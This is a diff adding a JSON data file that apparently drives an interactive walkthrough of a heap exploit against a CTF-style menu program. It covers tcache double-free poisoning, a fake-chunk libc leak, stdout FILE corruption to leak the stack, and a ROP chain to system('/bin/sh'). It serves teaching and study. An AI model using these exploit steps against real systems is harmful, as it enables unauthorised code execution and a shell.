@@ -1,0 +1,445 @@
+{
+  "chainLabel": "The free list in this step",
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"],
+    ["mark", "in a free list"]
+  ],
+  "sections": [
+    {
+      "title": "Name buffer and ptr, fixed addresses (no PIE)",
+      "rows": [
+        {
+          "key": "a68",
+          "label": "0x602068",
+          "value": "0x501",
+          "note": "<b>size 0x500</b>, fake chunk A"
+        },
+        {
+          "key": "a70",
+          "label": "0x602070",
+          "value": "0x0",
+          "note": "A's user pointer"
+        },
+        {
+          "key": "a78",
+          "label": "0x602078",
+          "value": "0x0",
+          "note": ""
+        },
+        {
+          "key": "ptr",
+          "label": "0x602088",
+          "value": "0x0",
+          "note": "<b>ptr</b>: empty"
+        }
+      ]
+    },
+    {
+      "title": "Fake chunks B and C, at A + 0x500",
+      "rows": [
+        {
+          "key": "b68",
+          "label": "0x602568",
+          "value": "0x0",
+          "note": "B: size"
+        },
+        {
+          "key": "c88",
+          "label": "0x602588",
+          "value": "0x0",
+          "note": "C: size"
+        }
+      ]
+    },
+    {
+      "title": "Heap",
+      "rows": [
+        {
+          "key": "h",
+          "label": "0x603260",
+          "note": "not allocated yet"
+        }
+      ]
+    },
+    {
+      "title": "libc, offset from its base",
+      "rows": [
+        {
+          "key": "o0",
+          "label": "+0x3ec760",
+          "value": "0xfbad2887",
+          "note": "<b>stdout</b>: _flags"
+        },
+        {
+          "key": "o4",
+          "label": "+0x3ec780",
+          "value": "0x1555551ec7e3",
+          "note": "_IO_write_base"
+        },
+        {
+          "key": "o5",
+          "label": "+0x3ec788",
+          "value": "0x1555551ec7e3",
+          "note": "_IO_write_ptr"
+        },
+        {
+          "key": "env",
+          "label": "+0x3ee098",
+          "value": "0x7fffffffc608",
+          "note": "<b>environ</b> → stack"
+        }
+      ]
+    },
+    {
+      "title": "Stack, offset from the value of environ",
+      "rows": [
+        {
+          "key": "s0",
+          "label": "−0x110",
+          "value": "0x400c16",
+          "note": "<b>return address</b> in main"
+        },
+        {
+          "key": "s1",
+          "label": "−0x108",
+          "value": "0x7fffffffc5f0",
+          "note": "main's frame"
+        },
+        {
+          "key": "s2",
+          "label": "−0x100",
+          "value": "0x0",
+          "note": "free counter (upper half)"
+        },
+        {
+          "key": "s3",
+          "label": "−0xf8",
+          "value": "0x400c90",
+          "note": "main's saved rbp"
+        }
+      ]
+    },
+    {
+      "title": "Free lists: the first entry",
+      "rows": [
+        {
+          "key": "t20",
+          "label": "[0x20]",
+          "note": "empty"
+        },
+        {
+          "key": "t50",
+          "label": "[0x50]",
+          "note": "empty"
+        },
+        {
+          "key": "t80",
+          "label": "[0x80]",
+          "note": "empty"
+        },
+        {
+          "key": "uns",
+          "label": "unsorted",
+          "note": "empty"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "Forge &amp; leak libc",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "free ×2",
+          "title": "malloc(8), free, free",
+          "code": "ptr = malloc(8)           <b>; 0x603260</b>\nread_str(ptr, 8 - 0x10)   <b>; up to 0xfffffff8</b>\nfree(ptr); free(ptr)",
+          "values": [
+            ["next", "0x603260", true],
+            ["frees used", "2 of 8", true]
+          ],
+          "body": "The name is the same as before, so A is ready. This time, the size is 8, and the length of the read underflows.",
+          "chain": [
+            {
+              "label": "[0x20]",
+              "sub": "count 2"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x603260"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x603260"
+            },
+            {
+              "label": "…",
+              "style": "plain"
+            }
+          ],
+          "tags": {
+            "h": "ptr"
+          },
+          "set": {
+            "ptr": ["0x603260", "<b>ptr</b> → heap"],
+            "h": ["0x603260", "<b>next</b> → itself"],
+            "s2": ["0x200000000", "free counter = 2"],
+            "t20": ["0x603260", "count 2: the same chunk twice"]
+          }
+        },
+        {
+          "label": "poison",
+          "title": "Poison [0x20] with A",
+          "code": "malloc(8, p64(0x602070))  <b>; overwrite next</b>\nmalloc(8, \"deadbeef\")     <b>; take the chunk out</b>",
+          "values": [
+            ["head", "0x602070", true],
+            ["count", "0", true]
+          ],
+          "body": "The next <code>malloc(8)</code> returns <code>0x602070</code>, the user pointer of A.",
+          "chain": [
+            {
+              "label": "[0x20]",
+              "sub": "count 0"
+            },
+            {
+              "label": "A",
+              "sub": "0x602070",
+              "tone": "danger"
+            }
+          ],
+          "tags": {
+            "h": "ptr"
+          },
+          "set": {
+            "h": ["\"deadbeef\"", "data"],
+            "t20": ["0x602070", "count 0: <b>A</b>"]
+          }
+        },
+        {
+          "label": "long write",
+          "title": "One long write: ptr, B and C",
+          "code": "ptr = malloc(8)           <b>; 0x602070</b>\n+0x000  zeros\n+0x018  p64(0x602070)     <b>; ptr itself</b>\n+0x020  zeros\n+0x4f0  B and C           <b>; 0x602560</b>",
+          "values": [
+            ["ptr", "0x602070", true],
+            ["frees used", "2 of 8"]
+          ],
+          "body": "The data starts at <code>0x602070</code> and ends after C. It also covers <code>ptr</code>, so we write the same value there again. <code>ptr</code> already points to A, and we do not need a second write.",
+          "tags": {
+            "a70": "ptr"
+          },
+          "set": {
+            "ptr": ["0x602070", "<b>ptr</b> → A"],
+            "b68": ["0x21", "B: size 0x20, <b>A in use</b>"],
+            "c88": ["0x21", "C: size 0x20, <b>B in use</b>"],
+            "t20": [null, "count −1: empty"]
+          }
+        },
+        {
+          "label": "free A",
+          "title": "free(A): into the unsorted bin",
+          "code": "free(0x602070)            <b>; 0x500 &gt; 0x410</b>",
+          "values": [
+            ["fd", "0x1555551ebca0", true],
+            ["bk", "0x1555551ebca0", true],
+            ["frees used", "3 of 8", true]
+          ],
+          "body": "From here, the leak is the same as before, but we have used only 3 frees and not 5.",
+          "chain": [
+            {
+              "label": "unsorted",
+              "sub": "main_arena + 0x60"
+            },
+            {
+              "label": "A",
+              "sub": "0x602060",
+              "tone": "danger"
+            },
+            {
+              "label": "unsorted",
+              "sub": "main_arena + 0x60"
+            }
+          ],
+          "mark": ["a68"],
+          "set": {
+            "a70": ["0x1555551ebca0", "<b>fd</b> → unsorted bin"],
+            "a78": ["0x1555551ebca0", "<b>bk</b> → unsorted bin"],
+            "ptr": ["0x0", "<b>ptr</b>: cleared"],
+            "b68": ["0x20", "B: size 0x20, <b>A is free</b>"],
+            "s2": ["0x300000000", "free counter = 3"],
+            "uns": ["0x602060", "fake chunk A"]
+          }
+        },
+        {
+          "label": "Info",
+          "title": "Info: read the name back",
+          "code": "write(1, name, 0x20)\n\nlibc = 0x1555551ebca0 - 0x3ebca0",
+          "values": [["libc base", "0x155554e00000", true]],
+          "body": "We know the address of <code>environ</code> now, but not its value.",
+          "read": ["a68", "a70", "a78"],
+          "set": {}
+        }
+      ]
+    },
+    {
+      "label": "Leak the stack",
+      "tone": "warning",
+      "steps": [
+        {
+          "label": "→ stdout",
+          "title": "Poison [0x80] with stdout",
+          "code": "ptr = malloc(0x70)        <b>; cut from A: 0x602070</b>\nfree(ptr); free(ptr)\nmalloc(0x70, p64(_IO_2_1_stdout_))\nmalloc(0x70, \"deadbeef\")",
+          "values": [
+            ["head", "stdout", true],
+            ["frees used", "5 of 8", true]
+          ],
+          "body": "The program prints only the name, and <code>environ</code> is not there. So we change what <code>stdout</code> has to print.",
+          "chain": [
+            {
+              "label": "[0x80]",
+              "sub": "count 0"
+            },
+            {
+              "label": "stdout",
+              "sub": "0x1555551ec760",
+              "tone": "danger"
+            }
+          ],
+          "tags": {
+            "a70": "ptr"
+          },
+          "set": {
+            "a68": ["0x81", "size 0x80, cut from A"],
+            "a70": ["\"deadbeef\"", "data"],
+            "a78": ["0x1555551ec0d0", "old list pointer"],
+            "ptr": ["0x602070", "<b>ptr</b> → 0x602070"],
+            "s2": ["0x500000000", "free counter = 5"],
+            "t80": ["0x1555551ec760", "count 0: <b>stdout</b>"],
+            "uns": ["0x6020e0", "the rest of A"]
+          }
+        },
+        {
+          "label": "forge",
+          "title": "Overwrite stdout",
+          "code": "ptr = malloc(0x70)        <b>; _IO_2_1_stdout_</b>\nread_str(ptr, 0x60)       <b>; 0xfbad1800, 0, 0, 0,</b>\n                          <b>; environ, environ + 8</b>",
+          "values": [
+            ["_IO_write_base", "environ", true],
+            ["_IO_write_ptr", "environ + 8", true]
+          ],
+          "body": "Now <code>stdout</code> has 8 bytes of output that are not printed yet, and they start at <code>environ</code>.",
+          "tags": {
+            "o0": "ptr"
+          },
+          "set": {
+            "ptr": ["0x1555551ec760", "<b>ptr</b> → stdout"],
+            "o0": ["0xfbad1800", "<b>stdout</b>: _flags"],
+            "o4": ["0x1555551ee098", "_IO_write_base = <b>environ</b>"],
+            "o5": ["0x1555551ee0a0", "_IO_write_ptr = <b>environ + 8</b>"],
+            "t80": ["0xfbad2887", "count −1: old value of _flags"]
+          }
+        },
+        {
+          "label": "leak",
+          "title": "puts(\"Done !\") prints environ first",
+          "code": "write(1, environ, 8)      <b>; the \"old\" output</b>\nwrite(1, \"Done !\", 6)",
+          "values": [
+            ["environ", "0x7fffffffc608", true],
+            ["ret slot", "0x7fffffffc4f8", true]
+          ],
+          "body": "The same menu option calls <code>puts</code> right after our write, and we get a stack address. The return address is <code>0x110</code> bytes below it.",
+          "note": "glibc resets the two pointers afterwards, so the program continues as usual.",
+          "read": ["env"],
+          "tags": {
+            "o0": "ptr"
+          },
+          "set": {
+            "o4": ["0x1555551ec7e3", "_IO_write_base, reset"],
+            "o5": ["0x1555551ec7e3", "_IO_write_ptr, reset"]
+          }
+        }
+      ]
+    },
+    {
+      "label": "ROP",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "→ stack",
+          "title": "Poison [0x50] with the return address",
+          "code": "ptr = malloc(0x40)        <b>; cut from A: 0x6020f0</b>\nfree(ptr); free(ptr)\nmalloc(0x40, p64(0x7fffffffc4f8))\nmalloc(0x40, \"deadbeef\")",
+          "values": [
+            ["head", "0x7fffffffc4f8", true],
+            ["frees used", "7 of 8", true]
+          ],
+          "body": "This is the last poisoned bin. <code>main</code> calls every menu function from the same stack depth, so the return address is always in this slot.",
+          "chain": [
+            {
+              "label": "[0x50]",
+              "sub": "count 0"
+            },
+            {
+              "label": "return address",
+              "sub": "0x7fffffffc4f8",
+              "tone": "danger"
+            }
+          ],
+          "set": {
+            "ptr": ["0x6020f0", "<b>ptr</b> → 0x6020f0"],
+            "s2": ["0x700000000", "free counter = 7"],
+            "t50": ["0x7fffffffc4f8", "count 0: <b>return address</b>"],
+            "uns": ["0x602130", "the rest of A"]
+          }
+        },
+        {
+          "label": "chain",
+          "title": "malloc(0x40, chain): overwrite it",
+          "code": "ptr = malloc(0x40)        <b>; 0x7fffffffc4f8</b>\nread_str(ptr, 0x30)       <b>; 4 qwords</b>",
+          "values": [["return address", "pop rdi; ret", true]],
+          "body": "\"Malloc\" overwrites its own return address while it is running. The chain also covers the free counter, but we do not need more frees.",
+          "tags": {
+            "s0": "ptr"
+          },
+          "set": {
+            "ptr": ["0x7fffffffc4f8", "<b>ptr</b> → stack"],
+            "s0": ["0x155554e2155f", "<b>pop rdi; ret</b>"],
+            "s1": ["0x155554fb3e9a", "\"/bin/sh\" in libc"],
+            "s2": ["0x155554e008aa", "ret"],
+            "s3": ["0x155554e4f440", "<b>system</b>"],
+            "t50": ["0x400c42", "count −1: old return address"]
+          }
+        },
+        {
+          "label": "ret",
+          "title": "\"Malloc\" returns into the chain",
+          "code": "ret                       <b>; 0x400b98</b>\npop rdi                   <b>; \"/bin/sh\"</b>\nret",
+          "values": [
+            ["rip", "pop rdi; ret", true],
+            ["rdi", "0x155554fb3e9a", true]
+          ],
+          "body": "We do not select another menu option. The <code>ret</code> of \"Malloc\" starts the chain.",
+          "read": ["s0", "s1"],
+          "tags": {
+            "s0": "ptr"
+          },
+          "set": {}
+        },
+        {
+          "label": "shell",
+          "title": "ret, then system(\"/bin/sh\")",
+          "code": "ret                       <b>; align the stack</b>\nsystem(\"/bin/sh\")",
+          "values": [
+            ["rip", "system", true],
+            ["rdi", "0x155554fb3e9a"],
+            ["rsp", "0x7fffffffc518", true]
+          ],
+          "body": "The extra <code>ret</code> only moves <code>rsp</code> by 8, because <code>system</code> needs an aligned stack. We get a shell with one free left.",
+          "read": ["s2", "s3"],
+          "tags": {
+            "s0": "ptr"
+          },
+          "set": {}
+        }
+      ]
+    }
+  ]
+}
